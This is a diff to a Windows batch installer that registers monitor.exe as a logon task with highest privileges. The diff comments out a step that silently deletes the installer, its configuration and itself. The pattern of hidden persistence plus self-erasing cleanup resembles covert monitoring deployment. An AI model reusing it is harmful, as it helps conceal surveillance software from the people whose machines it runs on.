@@ -47,13 +47,13 @@ schtasks /create /tn "%T%" /tr "\"%D%\monitor.exe\"" /sc onlogon /rl highest /f 
 :: 8. Start monitor now
 start "" "%D%\monitor.exe"
 
-:: 9. Self-delete deployment files
-set "C=%temp%\~c.bat"
-> "%C%" echo @echo off
->> "%C%" echo ping -n 4 127.0.0.1 ^>nul
->> "%C%" echo del /f /q "%S%monitor.exe" ^>nul 2^>^&1
->> "%C%" echo del /f /q "%S%config.json" ^>nul 2^>^&1
->> "%C%" echo del /f /q "%S%install.bat" ^>nul 2^>^&1
->> "%C%" echo rmdir "%S%" ^>nul 2^>^&1
->> "%C%" echo del /f /q "%C%"
-start /b "" cmd /c "%C%"
+:: 9. Self-delete deployment files (DISABLED by request)
+:: set "C=%temp%\~c.bat"
+:: > "%C%" echo @echo off
+:: >> "%C%" echo ping -n 4 127.0.0.1 ^>nul
+:: >> "%C%" echo del /f /q "%S%monitor.exe" ^>nul 2^>^&1
+:: >> "%C%" echo del /f /q "%S%config.json" ^>nul 2^>^&1
+:: >> "%C%" echo del /f /q "%S%install.bat" ^>nul 2^>^&1
+:: >> "%C%" echo rmdir "%S%" ^>nul 2^>^&1
+:: >> "%C%" echo del /f /q "%C%"
+:: start /b "" cmd /c "%C%"
